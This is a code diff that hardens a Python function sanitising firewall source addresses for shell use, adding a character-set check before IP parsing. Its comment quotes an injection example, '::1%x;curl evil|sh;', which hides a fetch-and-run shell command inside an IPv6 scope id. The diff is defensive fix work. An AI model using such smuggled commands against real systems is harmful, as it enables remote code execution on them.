@@ -224,11 +224,16 @@ def safe_firewall_source(value: str | None) -> str:
     text = (value or "").strip()
     if not text:
         return ""
-    try:
-        ipaddress.ip_network(text, strict=False)  # validates; a value that parses has only IP/CIDR chars
-        return text
-    except ValueError:
-        pass
+    # Charset gate BEFORE parsing: an IP or CIDR is only these characters. This is what makes returning the
+    # raw text safe to interpolate into a shell command — and it closes an ``ipaddress`` footgun: on 3.9+
+    # ``ip_network("::1%x;curl evil|sh;", strict=False)`` PARSES (the ``%<...>`` is kept verbatim as an IPv6
+    # scope id), so validating-then-returning-raw without this gate would smuggle shell metacharacters.
+    if re.fullmatch(r"[0-9A-Fa-f:./]+", text):
+        try:
+            ipaddress.ip_network(text, strict=False)
+            return text
+        except ValueError:
+            pass
     return text if _SAFE_HOSTNAME_RE.match(text) else ""
 
 
